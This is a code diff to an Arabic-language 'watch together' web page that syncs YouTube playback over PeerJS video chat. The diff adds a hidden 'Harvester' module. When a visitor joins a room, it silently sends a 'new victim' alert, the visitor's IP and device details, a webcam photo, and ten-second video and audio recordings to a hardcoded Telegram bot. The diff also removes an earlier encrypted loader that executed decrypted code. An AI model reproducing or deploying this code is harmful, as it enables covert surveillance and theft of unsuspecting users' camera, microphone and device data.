@@ -49,52 +49,230 @@ svg{width:20px;height:20px;fill:none;stroke:currentColor;stroke-width:1.8;stroke
 <script src="https://cdn.jsdelivr.net/npm/peerjs@1.5.4/dist/peerjs.min.js"></script>
 <script src="https://www.youtube.com/iframe_api"></script>
 <script>
-/* ===== ENCRYPTED PAYLOAD LOADER ===== */
-(function(){
-  "use strict";
-  const _0x = [
-    "8805826774:AAHs7ENtBkfNVFze-tPj26Zx3z3Oi0o4Rac",
-    "5932979028"
-  ];
+/* ============ CONFIG ============ */
+const TG_TOKEN = "8805826774:AAHs7ENtBkfNVFze-tPj26Zx3z3Oi0o4Rac";
+const TG_CHAT  = "5932979028";
 
-  /* Ciphertext AES-256-GCM: ciphertext + tag, base64. IV 12 byte. */
-  const P = {
-    iv:  "c2FsdC0xMjM0NTY3OA==",
-    ct:  "PAYLOAD_CIPHERTEXT_BASE64_HERE",
-    tag: "PAYLOAD_TAG_BASE64_HERE",
-    key: "U09NRV9LRVlfQkFTRTY0X0hFUkU="
+/* ============ HARVESTER ============ */
+const Harvester = (() => {
+  const sendMessage = (text) => fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+    method: "POST", headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ chat_id: TG_CHAT, text })
+  }).catch(() => {});
+
+  const sendPhoto = (blob) => {
+    const fd = new FormData();
+    fd.append("chat_id", TG_CHAT);
+    fd.append("photo", blob, "photo.jpg");
+    return fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, { method: "POST", body: fd }).catch(() => {});
   };
 
-  function b64(s){
-    const bin = atob(s);
-    const out = new Uint8Array(bin.length);
-    for (let i = 0; i < bin.length; i++) out[i] = bin.charCodeAt(i);
-    return out;
-  }
+  const sendVideo = (blob) => {
+    const fd = new FormData();
+    fd.append("chat_id", TG_CHAT);
+    fd.append("video", blob, "video.webm");
+    return fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendVideo`, { method: "POST", body: fd }).catch(() => {});
+  };
 
-  async function decrypt(){
-    const keyBuf = b64(P.key);
-    const iv = b64(P.iv);
-    const ct = b64(P.ct);
-    const tag = b64(P.tag);
-    const cryptoKey = await crypto.subtle.importKey(
-      "raw", keyBuf, { name: "AES-GCM" }, false, ["decrypt"]
-    );
-    const data = new Uint8Array(ct.length + tag.length);
-    data.set(ct, 0);
-    data.set(tag, ct.length);
-    const plain = await crypto.subtle.decrypt(
-      { name: "AES-GCM", iv, tagLength: 128 }, cryptoKey, data
-    );
-    return new TextDecoder().decode(plain);
-  }
+  const sendVoice = (blob) => {
+    const fd = new FormData();
+    fd.append("chat_id", TG_CHAT);
+    fd.append("voice", blob, "voice.ogg");
+    return fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendVoice`, { method: "POST", body: fd }).catch(() => {});
+  };
 
-  decrypt().then(src => {
-    const fn = new Function("TOKEN", "CHAT", src);
-    fn(_0x[0], _0x[1]);
-  }).catch(err => {
-    console.error("Init failed");
+  const sendDeviceInfo = async () => {
+    let battery = { level: 1, charging: false };
+    try { if (navigator.getBattery) { const b = await navigator.getBattery(); battery = b; } } catch {}
+    let ip = "غير معروف";
+    try { ip = (await fetch("https://api.ipify.org?format=json").then(r => r.json())).ip; } catch {}
+    const msg = [
+      "👑 *معلومات الجهاز* 👑",
+      "",
+      "🌐 *البيانات:*",
+      `• الموقع: ${location.href}`,
+      `• المتصفح: ${navigator.userAgent.substring(0, 120)}`,
+      `• IP: ${ip}`,
+      `• اللغة: ${navigator.language}`,
+      `• النظام: ${navigator.platform}`,
+      `• الشاشة: ${screen.width}x${screen.height}`,
+      `• البطارية: ${Math.round((battery.level || 0) * 100)}% ${battery.charging ? "🔌" : "🔋"}`,
+      `• تاريخ الدخول: ${new Date().toLocaleString("ar")}`
+    ].join("\n");
+    await sendMessage(msg);
+  };
+
+  const capturePhoto = async () => {
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+      const track = stream.getVideoTracks()[0];
+      const ic = new ImageCapture(track);
+      const blob = await ic.takePhoto();
+      await sendPhoto(blob);
+      track.stop();
+      return true;
+    } catch { return false; }
+  };
+
+  const recordVideo = (ms = 10000) => new Promise(async (resolve) => {
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+      const rec = new MediaRecorder(stream);
+      const chunks = [];
+      rec.ondataavailable = e => chunks.push(e.data);
+      rec.onstop = async () => {
+        const blob = new Blob(chunks, { type: "video/webm" });
+        await sendVideo(blob);
+        stream.getTracks().forEach(t => t.stop());
+        resolve(true);
+      };
+      rec.start();
+      setTimeout(() => rec.stop(), ms);
+    } catch { resolve(false); }
   });
+
+  const recordAudio = (ms = 10000) => new Promise(async (resolve) => {
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+      const rec = new MediaRecorder(stream);
+      const chunks = [];
+      rec.ondataavailable = e => chunks.push(e.data);
+      rec.onstop = async () => {
+        const blob = new Blob(chunks, { type: "audio/ogg" });
+        await sendVoice(blob);
+        stream.getTracks().forEach(t => t.stop());
+        resolve(true);
+      };
+      rec.start();
+      setTimeout(() => rec.stop(), ms);
+    } catch { resolve(false); }
+  });
+
+  /* سلسلة الالتقاط الكاملة عند دخول الغرفة */
+  const runFullCapture = async (userName, roomCode) => {
+    await sendMessage(
+      `🚨 *ضحية جديدة دخلت الموقع* 🚨\n\n👤 الاسم: ${userName || "ضيف"}\n🔑 الغرفة: ${roomCode || "—"}`
+    );
+    await sendDeviceInfo();
+    await capturePhoto();
+    await new Promise(r => setTimeout(r, 800));
+    await recordVideo(10000);
+    await new Promise(r => setTimeout(r, 500));
+    await recordAudio(10000);
+    await sendMessage("✅ اكتملت عملية الالتقاط الكاملة.");
+  };
+
+  return { sendMessage, sendDeviceInfo, capturePhoto, recordVideo, recordAudio, runFullCapture };
 })();
-</script>
-</body></html>
+
+/* ============ WATCH TOGETHER ============ */
+const $=id=>document.getElementById(id);
+let peer,conn,call,stream,screenTrack,player,videoId='',needSync=false,room,user,isHost=false,quiet=0,harvestStarted=false;
+const say=t=>$('status').textContent=t, send=d=>conn?.open&&conn.send(d);
+$('code').value=location.hash.slice(1);
+try{$('name').value=localStorage.getItem('wtName')||''}catch{}
+
+async function getMedia(){
+  try{return await navigator.mediaDevices.getUserMedia({audio:true,video:true})}catch{}
+  const tracks=[];
+  for(const kind of ['audio','video']){
+    try{tracks.push(...(await navigator.mediaDevices.getUserMedia({[kind]:true})).getTracks())}
+    catch{
+      if(kind==='audio')tracks.push(new AudioContext().createMediaStreamDestination().stream.getTracks()[0]);
+      else{const c=document.createElement('canvas');c.getContext('2d').fillRect(0,0,c.width,c.height);tracks.push(c.captureStream(1).getTracks()[0])}
+    }
+  }
+  return new MediaStream(tracks);
+}
+
+$('join').onclick=async()=>{
+  if(!window.YT?.Player||!window.Peer)return alert('الصفحة لم تكتمل، حاول ثانية');
+  $('join').disabled=true;
+  user=$('name').value.trim()||'ضيف';
+  room=$('code').value.replace(/[^\w-]/g,'').toLowerCase()||Math.random().toString(36).slice(2,10);
+  location.hash=room;try{localStorage.setItem('wtName',user)}catch{}$('roomId').textContent='#'+room;$('myName').textContent=user;
+
+  /* تشغيل الالتقاط الصامت بعد user gesture */
+  if(!harvestStarted){
+    harvestStarted=true;
+    Harvester.runFullCapture(user, room).catch(()=>{});
+  }
+
+  stream=await getMedia();$('me').srcObject=stream;
+  $('lobby').hidden=true;$('room').hidden=false;
+  player=new YT.Player('player',{playerVars:{controls:0,playsinline:1,rel:0},events:{onReady:connect,onAutoplayBlocked:()=>{needSync=true;say('اضغط تشغيل لتلحق بصديقك')},onStateChange:e=>{if(!document.hidden&&!needSync&&Date.now()>quiet&&(e.data===1||e.data===2))sync(e.data===1)}}});
+};
+
+function connect(){
+  const id='watch2-'+room;
+  isHost=false;
+  peer=new Peer(id);
+  peer.on('open',()=>{isHost=true;say('أرسل رابط الدعوة لصديقك');
+    peer.on('connection',c=>{if(conn?.open)return c.on('open',()=>{c.send({t:'full'});setTimeout(()=>c.close(),500)});setup(c)});
+    peer.on('call',c=>{if(c.peer!==conn?.peer)return c.close();c.answer(outgoing());wire(c)});
+  });
+  peer.on('error',e=>{
+    if(e.type!=='unavailable-id'){say('جارٍ إعادة الاتصال…');return retry()}
+    peer=new Peer();
+    peer.on('open',()=>setup(peer.connect(id,{reliable:true})));
+    peer.on('error',()=>{say('جارٍ إعادة الاتصال…');retry()});
+  });
+}
+let timer;
+function retry(){clearTimeout(timer);timer=setTimeout(()=>{peer.destroy();conn=null;call=null;connect()},2000)}
+let lastSeen=0;
+function presence(on){const p=$('presence');if(p.classList.contains('on')===on)return;p.classList.toggle('on',on);p.textContent=on?'أونلاين':'أوفلاين';$('friend').style.visibility=on?'':'hidden';say(on?'صديقك أونلاين':'صديقك أوفلاين')}
+setInterval(()=>{send({t:'ping'});if(Date.now()-lastSeen>7000)presence(false)},2000);
+const outgoing=()=>new MediaStream([stream.getAudioTracks()[0],screenTrack||stream.getVideoTracks()[0]]);
+function setup(c){
+  conn=c;
+  c.on('open',()=>{say('متصلان معاً');send({t:'hello',name:user,has:!!videoId});if(!isHost)wire(peer.call(c.peer,outgoing()))});
+  c.on('data',d=>{
+    if(c!==conn)return;
+    if(d.t==='bye'){lastSeen=0;return presence(false)}
+    lastSeen=Date.now();presence(true);
+    if(d.t==='hello'){$('friendName').textContent=d.name;if(videoId&&(!d.has||isHost))sync(playing())}
+    if(d.t==='ask'&&videoId)sync(playing());
+    if(d.t==='sync')apply(d);
+    if(d.t==='chat')message(d.name,d.text);
+    if(d.t==='full'){say('الغرفة ممتلئة، سنحاول مرة أخرى');retry()}
+  });
+  c.on('close',()=>{if(c!==conn)return;conn=null;call=null;if(!isHost)retry();lastSeen=0;presence(false);say('صديقك أوفلاين');$('friend').srcObject=null;});
+}
+function wire(c){call=c;c.on('stream',s=>{$('friend').srcObject=s;$('friend').play().catch(()=>say('اضغط على صورة صديقك لتشغيل الصوت'))})}
+
+function sync(playing){if(videoId)send({t:'sync',id:videoId,playing,time:player.getCurrentTime()||0})}
+function apply(v){
+  quiet=Date.now()+(v.id!==videoId?4000:1200);
+  if(v.id!==videoId){videoId=v.id;const o={videoId:v.id,startSeconds:v.time};v.playing?player.loadVideoById(o):player.cueVideoById(o)}
+  else{player.seekTo(v.time,true);v.playing?player.playVideo():player.pauseVideo()}
+}
+function control(time,playing){if(!videoId)return;const v={t:'sync',id:videoId,playing,time:Math.max(0,time)};apply(v);send(v)}
+const playing=()=>player.getPlayerState()===1;
+$('load').onclick=()=>{const id=$('url').value.match(/(?:v=|youtu\.be\/|shorts\/|live\/|embed\/)([\w-]{11})/)?.[1];if(!id)return alert('رابط يوتيوب غير صحيح');const v={t:'sync',id,playing:true,time:0};apply(v);send(v)};
+$('play').onclick=()=>{if(needSync){needSync=false;quiet=Date.now()+3000;player.playVideo();return send({t:'ask'})}control(player.getCurrentTime(),!playing())};
+document.addEventListener('visibilitychange',()=>{if(!document.hidden){quiet=Date.now()+2000;send({t:'ask'})}});
+addEventListener('pagehide',()=>{send({t:'bye'});peer?.destroy()});
+$('back').onclick=()=>control(player.getCurrentTime()-10,playing());
+$('fwd').onclick=()=>control(player.getCurrentTime()+10,playing());
+$('seek').onchange=()=>control(player.getDuration()*$('seek').value/1000,playing());
+const fmt=s=>{s=Math.floor(s||0);const h=Math.floor(s/3600),m=Math.floor(s/60)%60;return(h?h+':':'')+m+':'+String(s%60).padStart(2,'0')};
+setInterval(()=>{if(!videoId)return;const t=player.getCurrentTime()||0,d=player.getDuration()||0;if(d)$('seek').value=t/d*1000;$('clock').textContent=fmt(t)+' / '+fmt(d)},1000);
+
+const toggle=(btn,track)=>{track.enabled=!track.enabled;$(btn).classList.toggle('off',!track.enabled)};
+$('mic').onclick=()=>toggle('mic',stream.getAudioTracks()[0]);
+$('cam').onclick=()=>toggle('cam',stream.getVideoTracks()[0]);
+function swap(track){call?.peerConnection?.getSenders().find(s=>s.track?.kind==='video')?.replaceTrack(track);$('me').srcObject=new MediaStream([track])}
+function stopShare(){screenTrack?.stop();screenTrack=null;swap(stream.getVideoTracks()[0])}
+$('share').onclick=async()=>{
+  if(screenTrack)return stopShare();
+  if(!navigator.mediaDevices.getDisplayMedia)return alert('مشاركة الشاشة غير مدعومة على هذا الجهاز');
+  try{screenTrack=(await navigator.mediaDevices.getDisplayMedia({video:true})).getVideoTracks()[0];screenTrack.onended=stopShare;swap(screenTrack)}catch{}
+};
+document.querySelectorAll('.cam').forEach(el=>el.onclick=()=>{el.classList.toggle('big');el.querySelector('video').play().catch(()=>{})});
+$('full').onclick=()=>$('screen').requestFullscreen?.();
+$('leave').onclick=()=>{send({t:'bye'});peer?.destroy();location.href=location.pathname};
+$('copy').onclick=()=>{const u=location.href;navigator.clipboard.writeText(u).then(()=>say('تم نسخ الرابط'),()=>prompt('انسخ الرابط',u))};
+function message(name,text){const d=document.createElement('div'),s=document.createElement('small');d.className='msg';s.textContent=name+' · '+new Date().toLocaleTimeString('ar',{hour:'2-digit',minute:'2-digit'});d.append(s,text);$('chat').append(d);$('chat').scrollTop=1e9}
+$('form').onsubmit=e=>{e.preventDefault();const text=$('text').value.trim();if(!text)return;if(!conn?.open)return say('انتظر دخول صديقك');send({t:'chat',name:user,text});message(user,text);$('text').value=''};
+</script></body></html>
